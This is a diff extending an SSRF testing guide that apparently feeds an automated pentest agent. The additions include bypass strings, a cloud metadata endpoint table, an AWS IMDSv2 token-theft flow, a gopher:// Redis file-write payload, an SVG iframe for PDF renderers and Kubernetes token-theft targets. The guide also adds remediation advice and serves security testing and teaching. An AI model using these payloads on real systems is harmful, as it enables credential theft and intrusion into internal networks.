@@ -14,6 +14,13 @@ services (sometimes escalating to RCE on another internal host).
 Example: `url = input("Enter URL:"); response = requests.get(url)` — an attacker supplies
 `http://169.254.169.254/latest/meta-data/` and the server fetches AWS EC2 metadata on their behalf.
 
+**Variants**: *basic* (the fetched content is reflected directly in the response), *blind* (no
+content shown, but the request still happens — confirm via OOB), *semi-blind* (limited/indirect
+signal — status codes, error text, or response length differ without full content leakage),
+*time-based* (inferred purely from response timing deltas when there's no other signal),
+*out-of-band* (a secondary channel — DNS/HTTP callback — used for confirmation or exfiltration).
+Most real findings are a mix: start assuming blind, and upgrade your confidence as you find signal.
+
 ## Attack Surface
 
 **Direct URL parameters** — the most obvious case. Any parameter (query string or body) that
@@ -24,7 +31,8 @@ accepts a URL or path:
 **File import/upload features** — anything where the server fetches a file instead of you
 uploading it directly:
 - "Upload avatar from URL" — server downloads an image on your behalf
-- Image processing services (resizing, filters)
+- Image/media processing services (resizing, filters, transcoding, format conversion)
+- Document processors, and XML/JSON processors that support external entities
 - XML/SVG processing — if the app accepts XML/SVG, XXE can be used to force an SSRF request
 
 **Export & document generation** — one of the most productive places to find blind SSRF:
@@ -35,7 +43,8 @@ uploading it directly:
 
 **Webhooks & integrations** — modern apps talk to other services constantly:
 - Webhook/callback URL fields (e.g. "notify me at this URL when payment succeeds")
-- Third-party integrations (Slack, GitHub, Trello, etc.)
+- Third-party integrations (Slack, GitHub, Trello, etc.), cloud storage integrations, monitoring
+  systems, and API gateways/translation services that proxy a request on your behalf
 
 **Hidden headers** — some backends (analytics/monitoring tools especially) read certain headers
 and silently visit the URLs in them:
@@ -126,9 +135,32 @@ rejected ⇒ whitelist (look for Open Redirect or parser inconsistencies).
 | DigitalOcean | `http://169.254.169.254/metadata/v1/` | — | no header needed |
 | Alibaba | `http://100.100.100.200/latest/meta-data/` | — | |
 | AWS ECS | `http://169.254.170.2/v2/credentials/<GUID>` | — | needs the GUID from an env var |
+| Oracle Cloud | `http://169.254.169.254/opc/v1/instance/` | — | |
+| Equinix Metal | `http://169.254.169.254/metadata` | — | legacy `metadata.packet.net/userdata` now redirects here |
+| DigitalOcean (alt) | `http://169.254.169.254/metadata/v1.json` | — | JSON form of the DigitalOcean endpoint above |
+| OpenStack | `http://169.254.169.254/openstack/latest/meta_data.json` | — | |
 
 Identify the hosting provider from response/recon data before picking which metadata endpoint to
 try.
+
+**AWS IMDSv2 token-flow bypass.** Many SSRF filters block the well-known IP `169.254.169.254` but
+miss that IMDSv2 needs a two-step flow — PUT a token request, then GET with that token as a
+header. If the vulnerable sink can be made to issue non-GET requests or set arbitrary headers,
+this whole flow is exploitable through the SSRF, not just a plain GET:
+```
+# Step 1 — get a token (needs PUT + a custom header)
+PUT http://169.254.169.254/latest/api/token
+X-aws-ec2-metadata-token-ttl-seconds: 21600
+
+# Step 2 — use it
+GET http://169.254.169.254/latest/meta-data/iam/security-credentials/<ROLE>
+X-aws-ec2-metadata-token: <TOKEN_FROM_STEP_1>
+```
+Realistic ways an app SSRF sink ends up supporting this: it accepts a `method` parameter alongside
+`url` (`{"url": "...", "method": "PUT", "headers": {...}}`); it honors
+`X-HTTP-Method-Override: PUT` on a proxying request; or it's a webhook/API-gateway feature that
+was always meant to support arbitrary methods and headers. Check for all three before assuming
+IMDSv2 protects the target.
 
 ### Blacklist bypass techniques
 
@@ -154,6 +186,15 @@ try.
   server is listening on IPv6)
 - **`.localhost` TLD**: any arbitrary subdomain of `.localhost` resolves to loopback, e.g.
   `PayloadsAllTheThings.localhost`
+- **Case manipulation**: `http://LoCaLhOsT/` — some blacklists match case-sensitively
+- **Schema/slash confusion**: `http:////localhost/` — extra slashes some parsers silently collapse
+- **Percent-encoded octal/decimal octets**: `http://%32%31%36%2e%35%38%2e%32%31%34%2e%32%32%37`,
+  `http://0330.072.0326.0343`, `http://033016553343`
+- **Enclosed-alphanumeric Unicode homoglyphs**: circled/enclosed Unicode characters that render as
+  normal letters but bypass literal-string blacklists, e.g. `http://ⓔⓧⓐⓜⓟⓛⓔ.ⓒⓞⓜ` = `example.com`;
+  same idea with other Unicode lookalike scripts (e.g. `ⅰⅱⅲ.local`)
+- **Malformed/NaN-like hostnames** (parser-bug curiosities, worth a quick try, inconsistent across
+  stacks): `http://0xNaN.0xaN0NaN`, `http://NaN`, `http://0NaN.0NaN`
 
 ### Whitelist bypass via URL structure manipulation
 
@@ -178,6 +219,21 @@ try.
      e.g. `stockApi=/product/nextProduct?path=http://192.168.0.12:8080/admin`
   3. URL-encode the chained `?`, `=`, `&` characters so the outer request doesn't misparse them
      (Burp Suite: `Ctrl+U`)
+- **DNS spoofing an expired allowlisted domain**: if the whitelist trusts a specific domain and
+  that domain's registration has lapsed (check expiry), register it yourself and point it at your
+  own infrastructure — the SSRF filter's domain check passes legitimately
+- **Subdomain takeover of an allowlisted domain**: if the whitelist trusts `*.target.com` and one
+  of its subdomains has a dangling DNS record (points to a deprovisioned cloud resource — S3
+  bucket, Heroku app, etc.), claim that resource and you control a fully allowlisted origin — this
+  is the `subdomain_takeover` class in its own right, but it's also a direct SSRF-whitelist bypass
+  when the takeover target is one of the allowed hosts
+- **Host header / forwarding-header abuse**: against a permissive back-end proxy that trusts
+  `Host`, `X-Forwarded-Host`, or similar routing headers, sending a manipulated header value can
+  redirect where the backend actually connects even when the URL/path itself looks clean
+- **DNS-over-HTTPS enumeration**: query a public DoH resolver directly
+  (`https://dns.google/resolve?name=…`) from wherever you're testing to enumerate internal
+  hostnames the target's infrastructure might resolve — useful recon input for whitelist-bypass
+  domain guessing, independent of the target's own DNS
 
 ### URL parser inconsistency bypass
 
@@ -216,7 +272,10 @@ mismatch is the vulnerability.
   `ssrf.php?url=http://127.0.0.1:22`, `:80`, `:443`
 - **`gopher://`** — craft raw TCP payloads to text-based protocols, e.g. SMTP:
   `gopher://localhost:25/_MAIL%20FROM:<attacker@example.com>%0D%0A` — very high-value against
-  Redis/Memcache/FastCGI-style internal services
+  Redis/Memcache/FastCGI-style internal services. Concrete Redis example (writes a cron-style key
+  via `CONFIG SET`/`SAVE` — the classic Redis-to-file-write primitive, full detail in
+  `payloads/protocol_schemes.md`):
+  `gopher://127.0.0.1:6379/_SET%20ssrfkey%20%22Hello%20SSRF%22%0D%0ACONFIG%20SET%20dir%20%2Ftmp%2F%0D%0ACONFIG%20SET%20dbfilename%20redis.dump%0D%0ASAVE%0D%0AQUIT`
 - **`dict://`** — probe DICT-protocol services: `dict://<user>;<auth>@<host>:<port>/d:<word>:<database>:<n>`,
   e.g. `ssrf.php?url=dict://attacker:11111/`
 - **`sftp://`** — `ssrf.php?url=sftp://evil.com:11111/`
@@ -244,7 +303,21 @@ title, address field, etc.):
    `<iframe src="http://169.254.169.254/latest/meta-data/"></iframe>`,
    `<img src="http://127.0.0.1:8080/admin">`, or
    `<link rel="attachment" href="file:///etc/passwd">`
-2. Download and open the resulting PDF — if internal data (cloud secrets, localhost content)
+2. If the renderer strips raw `<iframe>`/`<img>` tags but still supports SVG, wrap the same idea
+   in an SVG `foreignObject` (renderers that handle SVG-in-HTML for charts/graphics often still
+   execute the embedded iframe):
+   ```xml
+   <svg xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" width="800" height="500">
+     <g>
+       <foreignObject width="800" height="500">
+         <body xmlns="http://www.w3.org/1999/xhtml">
+           <iframe src="http://169.254.169.254/latest/meta-data/" width="800" height="500"></iframe>
+         </body>
+       </foreignObject>
+     </g>
+   </svg>
+   ```
+3. Download and open the resulting PDF — if internal data (cloud secrets, localhost content)
    appears printed inside it, you've achieved SSRF through the renderer.
 
 ### SSRF redirect-status bypass
@@ -267,6 +340,44 @@ Redis Exporter.
 read, response not reflected), try uploading/serving an SVG containing JavaScript through the
 SSRF'd fetch path — some renderers execute it, turning a low-impact SSRF into stored/reflected XSS.
 
+### Cloud-native / Kubernetes & container pivoting
+
+When the SSRF vantage point is a container running in a cloud-native environment, the local
+network has an entirely separate layer of high-value internal services beyond the generic ones
+above. Full payload set in `payloads/kubernetes_container_pivot.md`; summary here:
+
+- **Kubelet API** (often unauthenticated or weakly authenticated): `10250` (full API — list pods,
+  execute commands in a container) and the legacy read-only `10255` (often still open)
+- **Service account token theft**: `file:///var/run/secrets/kubernetes.io/serviceaccount/token`
+  (via the SSRF's file-read path if it supports `file://`), then use that token as a Bearer
+  credential against the Kubernetes API (`https://kubernetes.default.svc/api/v1/...`) to list
+  pods/secrets in-cluster
+- **Service mesh admin surfaces**: Istio/Envoy admin (`:15000`, `:15001` — config dump, certs,
+  cluster/service topology), Pilot discovery (`:8080`), Linkerd proxy admin (`:4191`, `:4140`),
+  Consul Connect agent (`:8500`) — these leak full mesh topology and sometimes certificates
+- **Container runtime sockets**: Docker socket (`unix:///var/run/docker.sock`), containerd
+  (`unix:///run/containerd/containerd.sock`), CRI-O (`unix:///var/run/crio/crio.sock`) — if the
+  SSRF sink (or a chained gadget) can speak to a Unix socket, this is effectively host/node
+  container control
+- **Container-platform metadata services**: ECS Task Metadata v2/v3 (`169.254.170.2/v2/...`),
+  GCP Cloud Run metadata, Azure Container Instances metadata — same shape as the cloud metadata
+  table above but scoped to the container/task rather than the VM
+- **Cluster-internal dashboards**: Kubernetes Dashboard, Prometheus, Grafana, ArgoCD, Rancher —
+  typically reachable only via internal cluster DNS (`*.svc.cluster.local`), which an SSRF
+  vantage point inside the cluster can resolve even though the outside world can't
+
+### Framework-specific notes
+
+- **Node.js**: `axios` URL-validation bypasses (including path-relative URL confusion,
+  CVE-2024-39338 — fixed in ≥1.7.4, worth checking the target's pinned version); `http-proxy`
+  misconfigurations; vulnerabilities in the (deprecated) `request` module
+- **Python**: differences between `requests` and `urllib`/`urllib2` URL parsing (the same
+  divergence noted above under parser-inconsistency bypasses); Flask/Django have their own SSRF
+  prevention patterns worth checking if source is available
+- **Java**: `URLConnection` handling quirks; Spring's built-in SSRF protections and where they
+  fall short; Apache HttpClient behavior; Apache CXF Aegis databinding SSRF (CVE-2024-28752) —
+  check dependency versions if source/SCA data is available
+
 ## False Positives
 
 - A `500`/timeout after submitting a modified URL is **ambiguous on its own** — it can mean the
@@ -285,9 +396,34 @@ SSRF'd fetch path — some renderers execute it, turning a low-impact SSRF into 
 - Blind data exfiltration via OOB callback parameters
 - Escalation to stored/reflected XSS when direct SSRF impact is limited
 
+**Real-world precedent** (useful for impact framing, not a substitute for demonstrating your own
+target's actual impact): Capital One (2019) — cloud metadata service exploitation led to 100M+
+customer records exposed; GitLab (2019) — improper URL validation in an import feature allowed
+internal service access; Microsoft Purview (2025) — a misconfigured proxy endpoint allowed
+metadata-service access, leading to cross-tenant data exposure.
+
 ## Reporting Notes
 
 [Your own notes on scoring/write-up for SSRF findings go here.]
+
+**Remediation guidance to include when source/config access allows a concrete recommendation**
+(useful raw material for `reporter-agent`'s fix section — adapt to what's actually applicable):
+
+- *Input validation*: strict URL validation with a trusted RFC-3986 parser; validate in stages —
+  scheme first, then resolve and validate the IP/CIDR after DNS resolution (not before); use
+  allowlists for domains and IP ranges rather than denylists; validate URL scheme explicitly
+  (reject anything but the schemes actually needed)
+- *Network controls*: segment internal networks from the fetching service; egress-filter at the
+  network layer, not just in application code; disable unused URL schemes at the HTTP client
+  level; block the IMDSv2 token-acquire path (`PUT /latest/api/token`) for workloads that don't
+  need EC2 metadata; verify SNI matches the initial `Host` header on new TLS connections (mitigates
+  HTTP/2 connection coalescing bypasses)
+- *Application design*: prefer fetching by resource ID rather than an arbitrary attacker-supplied
+  URL; where a URL genuinely must be accepted, terminate the fetch in a sandboxed egress proxy
+  that re-validates the allowlist/IP-range *after* DNS resolution, not just on the raw string; for
+  webhooks specifically, prefer signed callbacks (HMAC) and a queue-based fetcher over synchronous
+  server-initiated requests; never follow redirects blindly — re-validate the target after every
+  hop, and disallow redirects into private address space entirely
 
 ## References
 
@@ -299,19 +435,26 @@ SSRF'd fetch path — some renderers execute it, turning a low-impact SSRF into 
   (referenced above for parser-inconsistency bypasses)
 - assetnote/blind-ssrf-chains — gadget chains for blind SSRF post-exploitation
 - `nip.io` — wildcard DNS-to-IP service, useful for localhost/internal-IP bypass domains
-- `1u.ms` — DNS rebinding utility
+- DNS rebinding utilities: `1u.ms`, `rbndr.us` (format: `make-<ip1>-<ip2>-rbndr.us`), Singularity
+  of Origin (GUI rebinding toolkit), `lockyfork/rebind` (self-hosted Docker rebinder),
+  DNSRebindToolkit (Python, customizable)
 - `r3dir.me` (Horlad) — hosted redirect service for redirect-based bypasses without your own
   redirect server
+- Tooling: Burp Collaborator, Burp Param Miner, Burp Turbo Intruder, Interactsh, SSRFmap,
+  Gopherus (gopher payload generator), SSRF Sheriff, FuzzDB (payload corpora)
 - `references/raw_notes.txt` — your original raw notes this file was organized from
+- `references/offensive-checklist-ssrf.md` — archived copy of
+  `SnailSploit/offensive-checklist/ssrf.md`, the source for the Kubernetes/container-pivoting,
+  IMDSv2-bypass, framework-specific, and remediation material added above
 
 ---
 
 Supporting files for this vulnerability class live alongside this README:
 
 - `wordlists/` — SSRF-prone parameter names for parameter mining
-- `payloads/` — cloud metadata endpoints, localhost/IP bypass strings, URL-parser bypass strings,
-  protocol-scheme payload examples (see the files already seeded here, pulled from the sections
-  above)
+- `payloads/` — cloud metadata endpoints (incl. IMDSv2 bypass), localhost/IP bypass strings,
+  URL-parser bypass strings, protocol-scheme payload examples, and Kubernetes/container pivot
+  endpoints (see the files already seeded here, pulled from the sections above)
 - `scripts/` — helper scripts (OOB spray tools, etc.) — empty for now, add your own
 
 `ssrf-agent` reads this file first, then checks these three directories and uses whatever it
